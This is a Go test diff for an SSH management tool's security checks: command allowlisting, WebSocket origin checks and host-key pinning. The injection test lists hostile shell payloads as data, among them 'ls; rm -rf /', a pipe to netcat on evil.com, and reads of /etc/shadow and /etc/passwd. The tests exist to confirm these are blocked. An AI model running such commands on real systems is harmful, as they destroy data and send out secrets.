@@ -4,6 +4,8 @@ import (
 	"crypto/ed25519"
 	"crypto/rand"
 	"encoding/pem"
+	"net"
+	"net/http"
 	"os"
 	"path/filepath"
 	"strings"
@@ -503,5 +505,165 @@ func TestRenderAgentSSHContext(t *testing.T) {
 		if strings.Contains(ctx, line) {
 			t.Fatalf("RenderAgentSSHContext leaked private key line %q", line)
 		}
+	}
+}
+
+func TestCheckGroupCommandAllowed_ShellMetacharInjection(t *testing.T) {
+	injections := []string{
+		"ls; rm -rf /",
+		"ls; id",
+		"cat foo | sh",
+		"uptime | nc evil.com 4444",
+		"echo $(id)",
+		"echo `id`",
+		"ls > /tmp/x",
+		"ls >/tmp/x",
+		"cat < /etc/shadow",
+		"ls\nid",
+		"ls\rid",
+		"uptime && id",
+		"uptime || id",
+		"uptime &",
+		"(id)",
+		"journalctl -u zenit; whoami",
+		"docker ps | xargs docker rm -f",
+		"uname -a $(cat /etc/passwd)",
+	}
+
+	roGroup := SSHGroup{
+		Name:       "Prod ReadOnly",
+		AccessMode: AccessReadOnly,
+	}
+	allowlistRWGroup := SSHGroup{
+		Name:            "Allowlist RW",
+		AccessMode:      AccessReadWrite,
+		AllowedCommands: []string{"ls", "cat ", "echo ", "uptime", "journalctl ", "docker ps", "uname "},
+	}
+
+	for _, payload := range injections {
+		if err := CheckGroupCommandAllowed(roGroup, payload); err == nil {
+			t.Errorf("read-only group MUST block injection payload %q", payload)
+		}
+		if err := CheckGroupCommandAllowed(allowlistRWGroup, payload); err == nil {
+			t.Errorf("allowlist group MUST block injection payload %q", payload)
+		}
+	}
+}
+
+func TestCheckWSOrigin(t *testing.T) {
+	makeReq := func(host, origin, secFetchSite string) *http.Request {
+		req, _ := http.NewRequest(http.MethodGet, "http://"+host+"/api/ssh/h1/ws", nil)
+		req.Host = host
+		if origin != "" {
+			req.Header.Set("Origin", origin)
+		}
+		if secFetchSite != "" {
+			req.Header.Set("Sec-Fetch-Site", secFetchSite)
+		}
+		return req
+	}
+
+	allowed := []*http.Request{
+		makeReq("127.0.0.1:3333", "", ""),
+		makeReq("127.0.0.1:3333", "", "same-origin"),
+		makeReq("127.0.0.1:3333", "http://127.0.0.1:3333", "same-origin"),
+		makeReq("127.0.0.1:3333", "http://localhost:3333", "same-site"),
+		makeReq("localhost:3333", "http://[::1]:3333", "same-site"),
+		makeReq("ops.internal.local:8443", "https://ops.internal.local:8443", "same-origin"),
+	}
+	for i, req := range allowed {
+		if !checkWSOrigin(req) {
+			t.Errorf("allowed case %d (host=%q origin=%q sec-fetch=%q) was rejected", i, req.Host, req.Header.Get("Origin"), req.Header.Get("Sec-Fetch-Site"))
+		}
+	}
+
+	rejected := []*http.Request{
+		makeReq("127.0.0.1:3333", "https://evil.example", "cross-site"),
+		makeReq("127.0.0.1:3333", "http://127.0.0.1:9999", "same-site"),
+		makeReq("127.0.0.1:3333", "http://localhost:4200", "same-site"),
+		makeReq("127.0.0.1:3333", "", "cross-site"),
+		makeReq("127.0.0.1:3333", "javascript:alert(1)", "cross-site"),
+		makeReq("127.0.0.1:3333", "null", "cross-site"),
+	}
+	for i, req := range rejected {
+		if checkWSOrigin(req) {
+			t.Errorf("rejected case %d (host=%q origin=%q sec-fetch=%q) was unexpectedly allowed", i, req.Host, req.Header.Get("Origin"), req.Header.Get("Sec-Fetch-Site"))
+		}
+	}
+}
+
+func TestHostKeyVerificationTOFUAndKnownHosts(t *testing.T) {
+	dir := t.TempDir()
+	store, err := NewStore(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	// Point known_hosts to an isolated non-existent file inside temp dir for clean TOFU test
+	store.knownHostsPath = filepath.Join(dir, "known_hosts")
+
+	h, err := store.Add(Host{
+		Name: "App Node",
+		Host: "10.0.0.10",
+		Port: 22,
+		User: "deploy",
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	_, pubLine1, fp1 := makeTestEd25519PEM(t, "host1")
+	pub1, _, _, _, err := ssh.ParseAuthorizedKey([]byte(pubLine1))
+	if err != nil {
+		t.Fatal(err)
+	}
+	_, pubLine2, _ := makeTestEd25519PEM(t, "attacker")
+	pub2, _, _, _, err := ssh.ParseAuthorizedKey([]byte(pubLine2))
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	remote := &net.TCPAddr{IP: net.ParseIP("10.0.0.10"), Port: 22}
+	cb := store.hostKeyCallback(h)
+
+	// 1. First connection pins key (TOFU)
+	if err := cb("10.0.0.10:22", remote, pub1); err != nil {
+		t.Fatalf("expected TOFU first connection to succeed, got: %v", err)
+	}
+	updated, ok := store.Get(h.ID)
+	if !ok || updated.HostKeyFingerprint != fp1 || updated.HostKey == "" {
+		t.Fatalf("expected HostKey & HostKeyFingerprint to be persisted after TOFU, got %+v", updated)
+	}
+
+	// 2. Subsequent connection with same key succeeds
+	if err := cb("10.0.0.10:22", remote, pub1); err != nil {
+		t.Fatalf("expected matching pinned key to succeed, got: %v", err)
+	}
+
+	// 3. Subsequent connection with different key (MITM) MUST fail hard!
+	if err := cb("10.0.0.10:22", remote, pub2); err == nil {
+		t.Fatalf("expected MITM mismatched host key to be rejected")
+	}
+
+	// 4. known_hosts mismatch rejects even on an unpinned host!
+	khFile := filepath.Join(dir, "known_hosts")
+	if err := os.WriteFile(khFile, []byte("10.0.0.20 "+strings.TrimSpace(string(ssh.MarshalAuthorizedKey(pub1)))+"\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	h2, err := store.Add(Host{
+		Name: "KnownHost Node",
+		Host: "10.0.0.20",
+		Port: 22,
+		User: "deploy",
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	remote2 := &net.TCPAddr{IP: net.ParseIP("10.0.0.20"), Port: 22}
+	cb2 := store.hostKeyCallback(h2)
+	if err := cb2("10.0.0.20:22", remote2, pub2); err == nil {
+		t.Fatalf("expected known_hosts key mismatch to be rejected")
+	}
+	if err := cb2("10.0.0.20:22", remote2, pub1); err != nil {
+		t.Fatalf("expected known_hosts matching key to succeed, got: %v", err)
 	}
 }
